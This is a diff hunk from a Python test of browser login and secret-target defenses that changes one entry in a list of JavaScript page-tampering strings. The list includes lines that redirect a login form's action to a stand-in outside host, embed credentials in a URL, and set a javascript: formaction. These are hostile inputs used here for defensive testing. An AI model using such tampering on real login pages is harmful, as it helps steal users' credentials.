@@ -567,7 +567,7 @@ def test_real_browser_login_and_secret_target_defenses(public_dns):
                     "document.querySelector('#p').readOnly = true",
                     "document.querySelector('#u').after(document.querySelector('#u').cloneNode())",
                     "document.body.appendChild(document.createElement('form')).append(document.querySelector('#p'))",
-                    "document.querySelector('form').replaceWith(...document.querySelector('form').children)",
+                    "document.body.append(document.querySelector('#s'))",
                     "document.querySelector('form').action = 'https://other.example/'",
                     "document.querySelector('form').action = 'http://user:password@fixture.example/'",
                     "document.querySelector('#s').setAttribute('formaction', 'javascript:void(0)')",
